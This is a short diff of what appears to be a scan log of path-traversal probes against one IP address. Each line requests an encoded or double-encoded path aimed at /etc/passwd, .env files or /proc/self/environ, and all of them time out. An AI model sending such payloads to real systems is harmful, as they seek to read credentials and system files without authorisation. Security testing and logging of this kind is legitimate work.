@@ -32,3 +32,5 @@ DNS ['205.209.110.82']
 === /%2fetc%2fpasswd                              code=0 ct= len=None sha= dt=8.01 <urlopen error timed out>
 === //etc/passwd                                  code=0 ct= len=None sha= dt=8.09 <urlopen error timed out>
 === /src//..//.env                                code=0 ct= len=None sha= dt=8.1 <urlopen error timed out>
+=== /src/..%2f..%2f..%2fproc%2fself%2fenviron     code=0 ct= len=None sha= dt=8.1 <urlopen error timed out>
+=== /src/%252e%252e%252f.env                      code=0 ct= len=None sha= dt=8.09 <urlopen error timed out>
